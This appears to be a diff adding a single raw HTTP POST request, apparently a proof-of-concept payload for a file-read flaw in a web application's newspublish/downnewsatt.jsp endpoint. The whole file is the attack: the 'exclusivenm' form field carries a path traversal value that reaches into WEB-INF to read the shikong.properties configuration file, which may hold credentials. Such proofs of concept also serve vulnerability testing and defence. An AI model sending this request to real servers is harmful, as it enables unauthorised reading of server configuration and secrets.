@@ -1,0 +1,5 @@
+POST /newspublish/downnewsatt.jsp HTTP/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded
+
+exclusivenm=../../WEB-INF/classes/shikong.properties
